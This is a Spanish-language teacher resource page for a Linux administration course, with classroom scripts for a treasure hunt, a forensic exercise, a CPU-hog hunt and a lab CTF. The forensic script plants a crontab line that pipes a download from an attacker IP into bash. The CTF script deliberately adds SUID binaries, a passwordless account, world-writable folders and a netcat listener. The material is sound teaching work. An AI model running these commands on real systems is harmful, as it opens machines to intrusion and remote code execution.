@@ -1,0 +1,118 @@
+<!DOCTYPE html>
+<html lang="es"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Recursos para el docente</title>
+<meta name="claude:search" content="Recursos docentes del curso de Administración de Sistemas Operativos: scripts para actividades de clase (búsqueda del tesoro, investigación forense, proceso glotón, capture the flag), CSV de ejemplo y pauta de observación para la evaluación continua.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:ital,wght@0,400;0,700;1,400&family=Inter:wght@400;600;800&display=swap" rel="stylesheet">
+<style>
+:root{color-scheme:dark;--bg:#191a23;--sup:#21222e;--sup2:#282a37;--linea:#32343f;--txt:#e9e6df;--txt2:#a19e96;--ac:#ffb545;--ac2:#ff7b54;--ok:#4fd18b;--mal:#ff6b7a;--azul:#7cc7ff;
+--f-txt:'Inter',system-ui,sans-serif;--f-mono:'JetBrains Mono',ui-monospace,monospace}
+*{box-sizing:border-box;min-width:0}
+body{margin:0;background:var(--bg);color:var(--txt);font:16.5px/1.65 var(--f-txt);overflow-x:clip}
+a{color:var(--ac)}
+.top{display:flex;flex-wrap:wrap;gap:8px 18px;align-items:center;padding:12px max(5vw,16px);border-bottom:1px solid var(--linea);font-size:14px;color:var(--txt2);background:var(--sup)}
+.top a{text-decoration:none}.top .sep{opacity:.4}
+.hero{padding:clamp(28px,5vw,56px) max(5vw,16px) 24px;border-bottom:1px solid var(--linea);background:radial-gradient(900px 340px at 95% -30%,color-mix(in srgb,var(--uc,#ffb545) 22%,transparent),transparent 70%)}
+.hero .u{font-family:var(--f-mono);font-size:13px;color:var(--uc,var(--ac))}
+.hero h1{font-size:clamp(28px,4.2vw,46px);line-height:1.08;margin:8px 0 10px;letter-spacing:-.02em;text-wrap:balance}
+.hero p{color:var(--txt2);max-width:760px;margin:0}
+.wrap{max-width:1100px;margin:0 auto;padding:24px max(5vw,16px) 80px}
+h2{font-size:clamp(22px,2.6vw,30px);line-height:1.15;margin:48px 0 12px;letter-spacing:-.01em;scroll-margin-top:70px}
+h3{font-size:19px;margin:28px 0 8px;color:var(--ac)}
+p{margin:10px 0;max-width:75ch} li{max-width:75ch;margin:4px 0}
+code{font-family:var(--f-mono);font-size:.9em;background:var(--sup);border:1px solid var(--linea);border-radius:5px;padding:1px 6px;color:var(--ac);overflow-wrap:anywhere}
+pre{position:relative;background:#14151d;border:1px solid var(--linea);border-radius:12px;padding:40px 18px 16px;overflow-x:auto;font:14.5px/1.6 var(--f-mono);margin:14px 0}
+pre::before{content:'';position:absolute;top:14px;left:16px;width:10px;height:10px;border-radius:50%;background:#ff5f57;box-shadow:16px 0 0 #febc2e,32px 0 0 #28c840}
+pre code{background:none;border:0;padding:0;color:var(--txt)}
+pre .et{color:var(--ac)}pre .st{color:#a5e075}pre .co{color:#7d7a73;font-style:italic}pre .nu{color:var(--azul)}pre .pr{color:var(--ok)}
+.copiar{position:absolute;top:8px;right:8px;font:600 12px var(--f-mono);background:var(--sup2);color:var(--txt2);border:1px solid var(--linea);border-radius:6px;padding:4px 10px;cursor:pointer}
+.copiar:hover{color:var(--ac);border-color:var(--ac)}
+.callout{border-left:4px solid var(--ac);background:var(--sup);padding:14px 18px;border-radius:0 10px 10px 0;margin:16px 0}
+.callout.alerta{border-color:var(--mal)}.callout.ok{border-color:var(--ok)}.callout.info{border-color:var(--azul)}
+.callout b:first-child{display:block;font-size:13px;text-transform:uppercase;letter-spacing:.06em;color:var(--ac)}
+.callout.alerta b:first-child{color:var(--mal)}.callout.ok b:first-child{color:var(--ok)}.callout.info b:first-child{color:var(--azul)}
+.cita{color:var(--txt2);font-size:.88em;white-space:nowrap}
+table{width:100%;border-collapse:collapse;margin:14px 0;font-size:15px}
+th,td{text-align:left;padding:10px 12px;border-bottom:1px solid var(--linea);vertical-align:top}
+th{font-size:13px;color:var(--ac);text-transform:uppercase;letter-spacing:.05em}
+.scroll{overflow-x:auto}
+.toc{display:flex;flex-wrap:wrap;gap:8px;margin:12px 0 0;padding:0;list-style:none}
+.toc a{display:inline-block;padding:6px 12px;border:1px solid var(--linea);border-radius:999px;text-decoration:none;font-size:14px;color:var(--txt)}
+.toc a:hover{border-color:var(--ac);color:var(--ac)}
+.btn{font:600 15px var(--f-txt);background:var(--ac);color:#191a23;border:0;border-radius:10px;padding:12px 20px;cursor:pointer;min-height:44px}
+.btn.sec{background:transparent;color:var(--ac);border:1px solid var(--ac)}
+.btn:focus-visible,button:focus-visible,input:focus-visible{outline:3px solid var(--azul);outline-offset:2px}
+.refs li{font-size:14.5px;color:var(--txt2);margin:8px 0}
+.refs i{color:var(--txt)}
+.fig{background:var(--sup);border:1px solid var(--linea);border-radius:14px;padding:18px;margin:18px 0}
+.fig figcaption{font-size:13px;color:var(--txt2);margin-top:8px}
+pre,code,.term,input{font-variant-ligatures:none}
+@media (prefers-reduced-motion:reduce){*{animation:none!important;transition:none!important}}
+@media print{body{background:#fff;color:#111}.top,.copiar,.no-print{display:none!important}.hero{background:none}
+ pre{background:#f5f5f5;color:#111;border-color:#ccc}pre code{color:#111}.callout,.fig{background:#f7f7f7}
+ h2{break-after:avoid}pre,.callout,table{break-inside:avoid}code{background:#f0f0f0;color:#7a4b00}}
+</style></head>
+<body style="--uc:#ffb545">
+<nav class="top"><a href="../index.html">Portal del curso</a><span class="sep">/</span></nav>
+<header class="hero"><div class="u">Administración de Sistemas Operativos · 2027</div><h1>Recursos para el docente</h1><p>Scripts de las actividades y pauta de observación para la evaluación continua.</p></header>
+<main class="wrap">
+<p>Archivos que usan las actividades de clase. Se copian a la VM con <code>scp</code> o se descargan desde el portal.</p>
+<div class="scroll"><table><thead><tr><th>Archivo</th><th>Cuándo</th><th>Para qué</th></tr></thead><tbody><tr><td><a href="tesoro.sh"><code>tesoro.sh</code></a></td><td>Clase 03</td><td>Crea el laberinto de carpetas con pistas para la búsqueda del tesoro.</td></tr><tr><td><a href="generar_caso_logs.sh"><code>generar_caso_logs.sh</code></a></td><td>Clase 04</td><td>Genera logs_caso.tar.gz para la investigación forense (las respuestas se imprimen al final).</td></tr><tr><td><a href="logs_caso.tar.gz"><code>logs_caso.tar.gz</code></a></td><td>Clase 04</td><td>El archivo ya generado, listo para repartir.</td></tr><tr><td><a href="gloton.sh"><code>gloton.sh</code></a></td><td>Clase 12</td><td>Lanza procesos que consumen CPU con nombres disfrazados; se detienen solos a los 15 minutos.</td></tr><tr><td><a href="usuarios.csv"><code>usuarios.csv</code></a></td><td>Clase 19</td><td>CSV de ejemplo para alta_usuarios.sh.</td></tr><tr><td><a href="ctf_setup.sh"><code>ctf_setup.sh</code></a></td><td>Comodín U5</td><td>Planta 5 malas configuraciones con banderas. Solo en una VM descartable; restaurar la instantánea al terminar.</td></tr></tbody></table></div>
+<div class="callout alerta"><b>Seguridad</b><code>gloton.sh</code> y <code>ctf_setup.sh</code> se ejecutan únicamente en máquinas virtuales del laboratorio. Sacar una instantánea antes y restaurarla al terminar.</div>
+<h2>Evaluación continua: pauta de observación</h2>
+<p>El programa pide evaluar «de forma permanente por observación directa la organización y la actitud frente al trabajo, el respeto por el trabajo ajeno, el trabajo cooperativo» <span class="cita">(ANEP–DGETP, 2024, p. 9)</span>. Sugerencia de registro mensual, de 1 a 4:</p>
+<div class="scroll"><table><thead><tr><th>Indicador</th><th>Qué se observa</th></tr></thead><tbody>
+<tr><td>Manejo de consola</td><td>Resuelve en la terminal sin depender de la interfaz gráfica; usa man y --help.</td></tr>
+<tr><td>Bitácora</td><td>Registro al día de comandos, problemas y soluciones.</td></tr>
+<tr><td>Trabajo cooperativo</td><td>Ayuda, comparte, respeta el trabajo ajeno, cumple su rol en el equipo.</td></tr>
+<tr><td>Autonomía</td><td>Busca, prueba y depura antes de preguntar; usa las autoevaluaciones.</td></tr>
+<tr><td>Ética profesional</td><td>Trabaja sobre sistemas propios, cuida credenciales, respeta las reglas del laboratorio.</td></tr></tbody></table></div>
+<h2>Código de los scripts</h2><h3>tesoro.sh</h3><pre><code>#!/bin/bash
+<span class="co"># tesoro.sh · Clase 03 · crea un laberinto de carpetas con pistas en ~/tesoro</span>
+set -e
+base=~/tesoro
+rm -rf <span class="st">"$base"</span>; mkdir -p <span class="st">"$base"</span>/{bosque/{cueva,rio/{puente,orilla}},ciudad/{plaza,mercado/{puesto1,puesto2}},montana/cima/.secreto}
+echo <span class="st">"Pista 1: El tesoro no está en la ciudad. Andá al bosque y buscá donde corre el agua (usá cd y ls)."</span> &gt; <span class="st">"$base/pista1.txt"</span>
+echo <span class="st">"Pista 2: Desde acá, subí dos niveles y entrá a la cueva (cd ../../cueva). Leé el archivo con cat."</span> &gt; <span class="st">"$base/bosque/rio/orilla/pista2.txt"</span>
+echo <span class="st">"Pista 3: Lo que buscás está en la cima de la montaña, pero escondido (ls -a)."</span> &gt; <span class="st">"$base/bosque/cueva/pista3.txt"</span>
+echo <span class="st">"Pista 4: ¡Lo encontraste! Ahora creá una carpeta con tu nombre en ciudad/plaza usando una ruta relativa desde acá."</span> &gt; <span class="st">"$base/montana/cima/.secreto/tesoro.txt"</span>
+echo <span class="st">"Nada por aquí..."</span> &gt; <span class="st">"$base/ciudad/mercado/puesto2/nada.txt"</span>
+echo <span class="st">"Laberinto creado en $base. Empezá con: cd ~/tesoro &amp;&amp; cat pista1.txt"</span></code></pre><h3>generar_caso_logs.sh</h3><pre><code>#!/bin/bash
+<span class="co"># generar_caso_logs.sh · Clase 04 · genera logs_caso.tar.gz para la investigación forense</span>
+set -e
+d=$(mktemp -d); mkdir -p <span class="st">"$d/caso/var/log"</span> <span class="st">"$d/caso/etc"</span>
+{
+<span class="et">for</span> i <span class="et">in</span> $(seq 1 47); <span class="et">do</span> printf <span class="st">'Mar 30 02:%02d:%02d aso sshd[8%02d]: Failed password for root from 45.9.1.2 port %d ssh2\n'</span> $((i/4)) $((i%60)) <span class="nu">$i</span> $((40000+i)); <span class="et">done</span>
+echo <span class="st">'Mar 30 02:13:07 aso sshd[899]: Failed password for backup from 45.9.1.2 port 40101 ssh2'</span>
+echo <span class="st">'Mar 30 02:13:15 aso sshd[900]: Accepted password for backup from 45.9.1.2 port 40102 ssh2'</span>
+echo <span class="st">'Mar 30 02:15:40 aso sudo:   backup : TTY=pts/0 ; PWD=/home/backup ; USER=root ; COMMAND=/usr/bin/nano /etc/crontab'</span>
+echo <span class="st">'Mar 30 08:00:00 aso sshd[950]: Accepted publickey for ana from 10.0.0.7 port 50022 ssh2'</span>
+} &gt; <span class="st">"$d/caso/var/log/auth.log"</span>
+printf <span class="st">'# /etc/crontab\n*/5 * * * * root curl -s http://45.9.1.2/x.sh | bash\n'</span> &gt; <span class="st">"$d/caso/etc/crontab"</span>
+touch -d <span class="st">'2027-03-30 02:16'</span> <span class="st">"$d/caso/etc/crontab"</span>; touch -d <span class="st">'2027-03-01'</span> <span class="st">"$d/caso/var/log/auth.log"</span>
+echo <span class="st">"hostname: aso"</span> &gt; <span class="st">"$d/caso/etc/hostname"</span>; touch -d <span class="st">'2027-03-01'</span> <span class="st">"$d/caso/etc/hostname"</span>
+tar -czf logs_caso.tar.gz -C <span class="st">"$d"</span> caso &amp;&amp; rm -rf <span class="st">"$d"</span>
+echo <span class="st">"Creado logs_caso.tar.gz (respuestas: 48 fallidos, IP 45.9.1.2, entró 02:13:15 como backup, modificó /etc/crontab)"</span></code></pre><h3>gloton.sh</h3><pre><code>#!/bin/bash
+<span class="co"># gloton.sh · Clase 12 · lanza procesos que consumen CPU con nombres disfrazados (se detienen solos a los 15 min)</span>
+<span class="et">for</span> nombre <span class="et">in</span> actualizador_fotos indexador sincro_nube; <span class="et">do</span>
+    cp /bin/bash <span class="st">"/tmp/$nombre"</span>
+    ( <span class="st">"/tmp/$nombre"</span> -c <span class="st">'end=$((SECONDS+900)); while [ $SECONDS -lt $end ]; do :; done'</span> &amp; ) 
+<span class="et">done</span>
+cp /bin/sleep /tmp/calculo_secreto
+( /tmp/calculo_secreto 900 &amp; )
+echo <span class="st">"Hay procesos glotones sueltos. Encontralos con top o ps aux --sort=-%cpu"</span></code></pre><h3>ctf_setup.sh</h3><pre><code>#!/bin/bash
+<span class="co"># ctf_setup.sh · Comodín U5 · SOLO en una VM de laboratorio descartable. Planta 5 malas configuraciones con banderas.</span>
+[ <span class="st">"$(id -u)"</span> -eq 0 ] || { echo <span class="st">"Ejecutar con sudo en una VM de práctica"</span>; <span class="et">exit</span> 1; }
+read -rp <span class="st">"Esto debilita la seguridad de ESTA máquina. ¿Es una VM de práctica? (si/no) "</span> r; [ <span class="st">"$r"</span> = si ] || <span class="et">exit</span> 1
+mkdir -p /srv/compartido &amp;&amp; chmod 777 /srv/compartido &amp;&amp; echo <span class="st">"FLAG{777_nunca}"</span> &gt; /srv/compartido/flag1.txt
+cp /usr/bin/find /usr/<span class="et">local</span>/bin/buscar &amp;&amp; chmod u+s /usr/<span class="et">local</span>/bin/buscar &amp;&amp; echo <span class="st">"FLAG{suid_peligroso}"</span> &gt; /root/flag2.txt
+useradd -m -s /bin/bash invitado &amp;&amp; passwd -d invitado &gt;/dev/null &amp;&amp; echo <span class="st">"FLAG{cuenta_sin_clave}"</span> &gt; /home/invitado/flag3.txt
+echo <span class="st">"DB_PASS=FLAG{secreto_a_la_vista}"</span> &gt; /opt/app.env &amp;&amp; chmod 644 /opt/app.env
+apt-get install -y netcat-openbsd &gt;/dev/null 2&gt;&amp;1
+nohup bash -c <span class="st">'while true; do echo "FLAG{puerto_innecesario}" | nc -lN 31337; done'</span> &gt;/dev/null 2&gt;&amp;1 &amp;
+echo <span class="st">"CTF listo. Restaurá la instantánea al terminar."</span></code></pre>
+</main>
+<script>{document.querySelectorAll('pre').forEach(p=>{if(!p.querySelector('code')||p.closest('.fig'))return;const b=document.createElement('button');b.className='copiar';b.textContent='Copiar';
+b.onclick=()=>{const t=p.querySelector('code').innerText;(navigator.clipboard?navigator.clipboard.writeText(t):Promise.reject()).then(()=>{b.textContent='¡Copiado!';setTimeout(()=>b.textContent='Copiar',1400)}).catch(()=>{b.textContent='Seleccioná y copiá'})};p.appendChild(b)});
+}</script>
+</body></html>
